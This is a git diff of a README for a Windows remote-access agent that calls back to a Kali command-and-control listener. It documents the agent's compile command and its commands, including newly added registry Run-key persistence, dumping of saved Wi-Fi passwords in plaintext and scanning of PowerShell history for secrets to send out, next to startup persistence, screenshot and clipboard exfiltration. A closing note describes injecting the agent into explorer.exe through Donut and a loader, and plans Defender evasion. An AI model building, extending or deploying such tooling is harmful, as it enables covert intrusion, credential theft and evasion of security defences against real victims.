@@ -23,7 +23,7 @@ serverAddr.sin_addr.s_addr = inet_addr("192.168.x.x"); // <-- Your Kali IP
 From the folder containing client.cpp, compile with MinGW:
 
 ```powershell
-g++ client.cpp -o client.exe -lws2_32 -lurlmon -lgdi32 -luser32 -static
+g++ client.cpp -o client.exe -lws2_32 -lurlmon -lgdi32 -luser32 -ladvapi32 -static
 ```
 
 Required libraries:
@@ -35,6 +35,8 @@ Required libraries:
 -lgdi32: Screen capture / GDI (screenshot command)
 
 -luser32: Clipboard & MessageBox APIs (getclipboard, popup)
+
+-ladvapi32: Registry APIs (rg_persist command)
 
 -static: Standalone executable with no external MinGW DLL dependencies
 
@@ -65,11 +67,15 @@ Standard Windows commands (whoami, dir, type, tasklist, etc.) work as a normal r
 
 Custom Commands
 
-Command	Description	Example
++ Command	Description	Example
 
 + sysinfo	Hostname, username, domain, Windows build (Win10/11), admin status	sysinfo
 
++ getip	Lists local IPv4 addresses	getip
+
 + persist	Copies client.exe to %APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup	persist
+
++ rg_persist	Adds a Registry Run key (HKCU\...\Run) pointing to the current binary	rg_persist
 
 + popup <msg>	Spawns a MessageBox on the target	popup hello from C2
 
@@ -83,12 +89,15 @@ Command	Description	Example
 
 + kill <pid>	Terminates the process with the given PID (checks ERROR_ACCESS_DENIED / invalid PID)	kill 28708
 
++ wifi	Lists saved Wi-Fi profiles (SSID) and plaintext PSKs via netsh wlan show profile ... key=clear	wifi
+
++ histenum	Scans PowerShell PSReadLine history (%APPDATA%\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt) for sensitive keywords and sends matched lines	histenum
+
 + show cmd	Prints the command panel again	show cmd
 
 + exit	Closes the socket and exits the agent	exit
 
 ## 📸 Viewing Exfiltrated Screenshots (Kali)
-
 When you run screenshot, listener.py saves the transferred BMP in your current directory:
 
 ```bash
@@ -114,6 +123,16 @@ Screenshot exfil:
 On Kali C2: screenshot
 
 Wait for [+] Saved file: screen.bmp
+
+Wi-Fi keys:
+
+On Kali C2: wifi
+
+PowerShell history scan:
+
+Run a few commands in PowerShell first so the history file gets written
+
+On Kali C2: histenum
 
 ## ⚠️ Stage 2 Note (Loader / Donut)
 The standalone .exe runs cleanly when tested directly against Defender. When weaponized through Donut + the C Loader (VirtualAllocEx + CreateRemoteThread into explorer.exe), Defender's behavioral engine flags the injection/PE-mapping behavior. Evasion upgrades (APC injection / direct syscalls / removing Donut bypass flags) are part of the next stage.
